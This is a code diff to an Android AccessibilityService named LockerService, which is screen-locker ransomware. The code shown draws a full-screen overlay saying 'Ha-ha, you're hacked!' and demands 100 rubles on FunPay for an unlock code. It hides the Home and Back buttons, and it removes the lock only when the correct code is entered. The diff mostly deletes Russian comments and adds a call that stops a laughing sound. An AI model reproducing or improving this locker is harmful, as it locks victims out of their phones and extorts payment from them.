@@ -2,7 +2,6 @@ package com.example.locker;
 
 import android.accessibilityservice.AccessibilityService;
 import android.content.Context;
-import android.graphics.Color;
 import android.graphics.PixelFormat;
 import android.os.Build;
 import android.view.Gravity;
@@ -54,19 +53,17 @@ public class LockerService extends AccessibilityService {
 
         LinearLayout layout = new LinearLayout(this);
         layout.setOrientation(LinearLayout.VERTICAL);
-        layout.setBackgroundColor(0xFF000000); // Черный фон
+        layout.setBackgroundColor(0xFF000000);
         layout.setPadding(60, 150, 60, 60);
         layout.setGravity(Gravity.CENTER_HORIZONTAL);
 
-        // Заголовок "Ха-ха"
         TextView title = new TextView(this);
         title.setText("ХА-ХА, ТЫ ВЗЛОМАН!");
         title.setTextSize(30);
-        title.setTextColor(0xFFFF0000); // Красный цвет
+        title.setTextColor(0xFFFF0000);
         title.setGravity(Gravity.CENTER);
         title.setPadding(0, 0, 0, 50);
 
-        // Текст про выкуп
         TextView ransomText = new TextView(this);
         ransomText.setText("Чтобы получить код разблокировки, оплати 100 рублей на FunPay.\n\nКод придет после оплаты.");
         ransomText.setTextSize(18);
@@ -74,14 +71,12 @@ public class LockerService extends AccessibilityService {
         ransomText.setGravity(Gravity.CENTER);
         ransomText.setPadding(0, 0, 0, 50);
 
-        // Поле ввода
         EditText input = new EditText(this);
         input.setHint("Введи код");
         input.setTextColor(0xFFFFFFFF);
         input.setHintTextColor(0xFFAAAAAA);
         input.setGravity(Gravity.CENTER);
 
-        // Кнопка разблокировки
         Button btn = new Button(this);
         btn.setText("РАЗБЛОКИРОВАТЬ");
 
@@ -93,6 +88,7 @@ public class LockerService extends AccessibilityService {
         btn.setOnClickListener(v -> {
             if (input.getText().toString().equals(password)) {
                 isLocked = false;
+                MainActivity.stopLaughSound(); // Остановка музыки
                 if (windowManager != null && lockView != null) {
                     windowManager.removeView(lockView);
                     lockView = null;
@@ -106,8 +102,6 @@ public class LockerService extends AccessibilityService {
         lockView = layout;
         try {
             windowManager.addView(lockView, params);
-            
-            // Скрываем кнопки навигации (Домой, Назад)
             lockView.setSystemUiVisibility(
                     View.SYSTEM_UI_FLAG_IMMERSIVE_STICKY
                     | View.SYSTEM_UI_FLAG_HIDE_NAVIGATION
@@ -128,4 +122,4 @@ public class LockerService extends AccessibilityService {
             lockView = null;
         }
     }
-                }
+}
